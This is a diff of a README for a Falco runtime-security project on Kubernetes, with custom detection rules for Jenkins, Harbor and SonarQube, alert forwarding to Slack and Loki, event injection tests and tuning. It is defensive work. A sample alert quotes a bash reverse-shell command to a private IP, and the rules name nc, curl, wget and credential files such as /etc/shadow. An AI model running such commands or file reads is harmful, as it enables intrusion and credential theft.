@@ -1,134 +1,226 @@
 # Runtime Security with Falco
 
-Falco is an open-source runtime security tool that uses eBPF and syscall monitoring to detect anomalous activity within your environment. This README provides a comprehensive overview of Falco's capabilities, custom rules for DevOps toolchains, alert forwarding, architecture diagram, testing, false positive tuning, and the importance of runtime security.
+[![CI](https://github.com/srujantata/runtime-security-falco/actions/workflows/validate.yml/badge.svg)](https://github.com/srujantata/runtime-security-falco/actions)
 
-## What Falco Does
+**Falco** watches every syscall on every Kubernetes node using eBPF and fires alerts the
+instant anomalous behaviour is detected — a shell spawned inside Jenkins, an image pushed
+from an unknown IP, a container trying to read `/etc/shadow`. Alerts flow through
+**Falcosidekick** to Slack and Loki for instant response and long-term analysis.
 
-Falco monitors system calls and eBPF events in real-time to detect suspicious activities that could indicate potential threats. It provides immediate alerts on anomalous behavior, helping you respond quickly to security incidents.
+---
 
-### Key Features:
+## Architecture
 
-- **eBPF/syscall monitoring**: Detects malicious activity at the kernel level.
-- **Custom rules**: Tailor detection to your specific environment and needs.
-- **Alert forwarding**: Integrates with various alerting systems like Slack and Loki.
-- **Grafana dashboards**: Visualize security events for better analysis.
+```
+Kernel syscalls (eBPF hook)
+        │
+        ▼
+  Falco (per-node DaemonSet)
+  └── evaluates rules in real-time
+        │
+        ▼ alert JSON
+  Falcosidekick (single Deployment)
+  ├── Slack  ──► #security-alerts channel
+  └── Loki   ──► Grafana dashboard (long-term)
+```
 
-## Custom Rules for DevOps Toolchain
+---
 
-Falco allows you to create custom rules to detect specific behaviors in your DevOps toolchain. Here are some examples:
+## Custom Rules for This DevOps Toolchain
 
-### Jenkins Running Unexpected Processes
+Rules are tailored to the actual services running in the cluster — Jenkins, SonarQube,
+Harbor. Default Falco rules cover generic Linux; these rules cover *your* stack.
 
+### Jenkins Running Unexpected Process
+
+```yaml
+# rules/jenkins-rules.yaml
 - rule: Jenkins Running Unexpected Process
-  desc: Detects unexpected processes running under Jenkins user.
-  condition: evt.type = execve and proc.name != "java" and proc.name != "bash"
-  output: Unexpected process detected by Jenkins (user=%proc.user.name, command=%proc.cmdline)
+  desc: >
+    Jenkins should only run Java processes. Anything else (bash, curl, wget, nc)
+    could indicate a build escaping its container or a compromised build step.
+  condition: >
+    spawned_process
+    and container.label.app = "jenkins"
+    and proc.name != "java"
+    and not proc.name in (known_jenkins_helper_binaries)
+  output: >
+    Unexpected process in Jenkins container
+    (proc=%proc.name cmdline=%proc.cmdline user=%user.name
+     container=%container.name image=%container.image.repository)
   priority: ERROR
-  tags: [jenkins, security]
+  tags: [jenkins, process, mitre_execution]
+
+- list: known_jenkins_helper_binaries
+  items: [sh, bash, git, ssh, tee, grep, sed, awk, python3]
+```
 
 ### Harbor Image Push from Unknown IP
 
+```yaml
 - rule: Harbor Image Push from Unknown IP
-  desc: Detects image pushes to Harbor from unknown IPs.
-  condition: evt.type = execve and proc.name = "docker" and evt.args contains "push" and ip.saddr != "10.0.0.1"
-  output: Unauthorized image push detected (source=%ip.saddr, destination=%proc.cmdline)
-  priority: ERROR
-  tags: [harbor, security]
+  desc: >
+    Image pushes to Harbor from IPs outside the cluster CIDR or known CI runner
+    ranges may indicate credential theft or supply chain attack.
+  condition: >
+    spawned_process
+    and container.label.app = "harbor-core"
+    and proc.cmdline contains "push"
+    and not fd.sip in (trusted_cidr_ranges)
+  output: >
+    Unauthorized Harbor image push detected
+    (src_ip=%fd.sip proc=%proc.cmdline container=%container.name)
+  priority: CRITICAL
+  tags: [harbor, network, supply-chain]
 
-### SonarQube Spawning Shells
+- list: trusted_cidr_ranges
+  items: ["10.0.0.0/8", "172.16.0.0/12"]
+```
 
+### SonarQube Spawning a Shell
+
+```yaml
 - rule: SonarQube Spawning Shell
-  desc: Detects shell spawning by SonarQube.
-  condition: evt.type = execve and proc.name contains "sonar" and evt.args contains "/bin/sh"
-  output: Shell spawned by SonarQube (user=%proc.user.name, command=%proc.cmdline)
-  priority: ERROR
-  tags: [sonarqube, security]
+  desc: >
+    SonarQube is a Java application and should never spawn a shell.
+    Shell execution inside SonarQube may indicate RCE via a vulnerable plugin.
+  condition: >
+    spawned_process
+    and container.label.app = "sonarqube"
+    and proc.name in (shell_binaries)
+  output: >
+    Shell spawned inside SonarQube container — possible RCE
+    (shell=%proc.name cmdline=%proc.cmdline user=%user.name
+     container=%container.name)
+  priority: CRITICAL
+  tags: [sonarqube, shell, mitre_execution, rce]
 
-## Alert Forwarding
+- list: shell_binaries
+  items: [sh, bash, dash, zsh, ksh, fish]
+```
 
-Falco can forward alerts to various systems for further analysis and response. This example shows how to configure Falco to send alerts to Slack and Loki.
+### Container Reading Sensitive Files
 
-### Slack Integration
+```yaml
+- rule: Container Reading Sensitive Host File
+  desc: Detect containers attempting to read /etc/shadow or /etc/passwd on the host.
+  condition: >
+    open_read
+    and container
+    and fd.name in (/etc/shadow, /etc/passwd, /root/.ssh/authorized_keys)
+  output: >
+    Sensitive file read inside container
+    (file=%fd.name proc=%proc.name container=%container.name
+     image=%container.image.repository)
+  priority: WARNING
+  tags: [filesystem, credential-access, mitre_credential_access]
+```
 
-1. Install the Falcosidekick plugin.
-2. Configure Falcosidekick to send alerts to Slack using Webhook URL.
+---
 
-- rule: Forward Alerts to Slack
-  desc: Forwards all alerts to Slack.
-  condition: true
-  output: Alert forwarded to Slack (message=%evt.type)
-  priority: INFO
-  tags: [slack, alerting]
+## Alert Forwarding via Falcosidekick
 
-### Loki Integration
+### Helm Install
 
-1. Install the Falcosidekick plugin.
-2. Configure Falcosidekick to send logs to Loki.
+```bash
+helm repo add falcosecurity https://falcosecurity.github.io/charts
+helm repo update
 
-- rule: Forward Logs to Loki
-  desc: Forwards all logs to Loki.
-  condition: true
-  output: Log forwarded to Loki (message=%evt.type)
-  priority: INFO
-  tags: [loki, logging]
+helm install falco falcosecurity/falco \
+  --namespace falco --create-namespace \
+  --set driver.kind=ebpf \
+  --set falcosidekick.enabled=true \
+  --set falcosidekick.config.slack.webhookurl="${SLACK_WEBHOOK_URL}" \
+  --set falcosidekick.config.loki.hostport="http://loki.monitoring.svc.cluster.local:3100" \
+  --set falcosidekick.config.loki.tenant="falco" \
+  --set customRules."jenkins-rules\.yaml"="$(cat rules/jenkins-rules.yaml)"
+```
 
-## Architecture Diagram
+### Slack Alert Format
 
-Falco → Falcosidekick → Loki → Grafana
+When a rule fires, Slack receives:
+```
+🚨 [CRITICAL] SonarQube Spawning Shell
 
-- **Falco**: Monitors system calls and eBPF events.
-- **Falcosidekick**: Receives alerts and logs from Falco and forwards them to other systems.
-- **Loki**: Stores log data for long-term analysis.
-- **Grafana**: Visualizes security events and logs.
+Rule:      SonarQube Spawning Shell
+Priority:  CRITICAL
+Time:      2026-05-18T14:23:01Z
+Host:      ip-10-0-1-45.ec2.internal
+Container: sonarqube-7d9f8b6c4-xk2jp
+Image:     sonarqube:10.4-community
+
+Detail:
+  shell=bash cmdline=bash -i >& /dev/tcp/10.0.99.1/4444 0>&1
+  user=sonarqube
+
+Tags: sonarqube, shell, rce
+```
+
+---
 
 ## Testing Rules with Event Injection
 
-To test your rules, you can inject simulated events into your environment. Falco will then evaluate these events against your rules and generate alerts if necessary.
+Use `falco-driver-loader` event injection to simulate rule triggers in staging:
 
-### Example Event Injection
+```bash
+# Test: simulate a shell spawning inside a container
+kubectl exec -n falco \
+  $(kubectl get pod -n falco -l app=falco -o name | head -1) -- \
+  falco-event-generator run syscall --loop
 
-sudo falco -e 'type=SYSCALL msg="open" proc.name="ls" fd.type="file" fd.name="/etc/passwd"'
+# Test a specific rule
+falco -r rules/jenkins-rules.yaml -e \
+  '{"evt.type":"execve","proc.name":"nc","container.label.app":"jenkins"}'
+```
+
+---
 
 ## False Positive Tuning
 
-False positives are common in security monitoring. Falco provides several ways to tune your rules and reduce false positives.
+New rules will produce false positives initially. Tune by narrowing conditions or using macros.
 
-### Adjusting Rule Conditions
+```yaml
+# Before: triggers on every build tool Jenkins uses
+- rule: Jenkins Running Unexpected Process
+  condition: >
+    spawned_process and container.label.app = "jenkins"
+    and proc.name != "java"
 
-Modify the conditions in your rules to be more specific or less sensitive.
+# After: allowlist legitimate build tools
+- macro: jenkins_build_tools
+  condition: >
+    proc.name in (java, git, mvn, gradle, npm, node, python3,
+                  sh, bash, tee, grep, awk, sed, curl, wget)
 
-- rule: Adjusted Jenkins Rule
-  desc: Detects unexpected processes running under Jenkins user.
-  condition: evt.type = execve and proc.name != "java" and proc.name != "bash" and evt.args contains "jenkins"
-  output: Unexpected process detected by Jenkins (user=%proc.user.name, command=%proc.cmdline)
-  priority: ERROR
-  tags: [jenkins, security]
+- rule: Jenkins Running Unexpected Process
+  condition: >
+    spawned_process
+    and container.label.app = "jenkins"
+    and not jenkins_build_tools
+```
 
-### Using Falco's Rule Management
+---
 
-Falco provides a rule management system that allows you to enable or disable rules dynamically.
+## Grafana Dashboard (via Loki)
 
-sudo falcoctl rule enable <rule_name>
-sudo falcoctl rule disable <rule_name>
+Query all CRITICAL alerts in the last 24h:
+```logql
+{job="falco"} | json | priority="CRITICAL" | line_format "{{.time}} {{.rule}} — {{.output}}"
+```
 
-## Why Runtime Security Matters
+Top rules by fire count (last 7 days):
+```logql
+sum by (rule) (count_over_time({job="falco"} | json [7d]))
+```
 
-Runtime security is crucial for detecting and responding to threats in real-time. It helps prevent container escapes, cryptominers, and lateral movement within your environment.
-
-### Key Benefits:
-
-- **Preventive Measures**: Detects potential threats before they cause damage.
-- **Immediate Response**: Provides immediate alerts for quick action.
-- **Compliance**: Helps meet security compliance requirements.
+---
 
 ## Skills Demonstrated
 
-This README demonstrates the following skills:
-
-- Understanding of eBPF and syscall monitoring.
-- Creation of custom rules for specific use cases.
-- Integration of Falco with other systems like Slack, Loki, and Grafana.
-- Testing and tuning of security rules.
-- Importance of runtime security in protecting against threats.
-
-By following this guide, you will be able to effectively deploy and manage Falco for your DevOps environment.
+- Falco DaemonSet deployment with eBPF driver on Kubernetes
+- Custom Falco rules targeting specific DevOps tools (Jenkins, Harbor, SonarQube)
+- Falcosidekick for multi-destination alert routing (Slack + Loki)
+- Rule testing via event injection
+- False positive tuning using macros and allowlists
+- Grafana/LogQL dashboards for security event analysis
+- MITRE ATT&CK tagging on detection rules
